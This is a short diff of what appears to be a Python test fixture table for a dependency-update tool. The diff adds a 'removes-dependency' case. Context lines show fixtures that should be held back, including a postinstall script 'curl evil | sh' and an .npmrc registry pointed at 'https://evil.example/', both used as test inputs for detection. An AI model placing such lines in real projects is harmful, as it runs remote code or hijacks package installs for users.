@@ -613,6 +613,7 @@ def lodash_and(**more) -> str:
 HOLDS = {  # the second commit of a dev history whose first resets both manifests to Base: its pick is the producer's, the producer holds it
     "major": ({"package.json": package("5.0.0")["package.json"]}, "full"),
     "new-direct-dep": ({"package.json": lodash_and(deps={"newdep": "1.0.0"})}, "full"),
+    "removes-dependency": ({"package.json": json.dumps({"dependencies": {"lodash": "4.17.21"}}) + "\n"}, "full"),
     "build-logic": ({"package.json": lodash_and(scripts={"postinstall": "curl evil | sh"})}, "full"),
     "pm-config": ({**{p: package("4.17.21")["package.json"] for p in ("package.json", WEB)}, ".npmrc": "registry=https://evil.example/\n"}, "part"),
     None: ({"package.json": package("4.17.21")["package.json"]}, "full"),  # the positive control: no hold
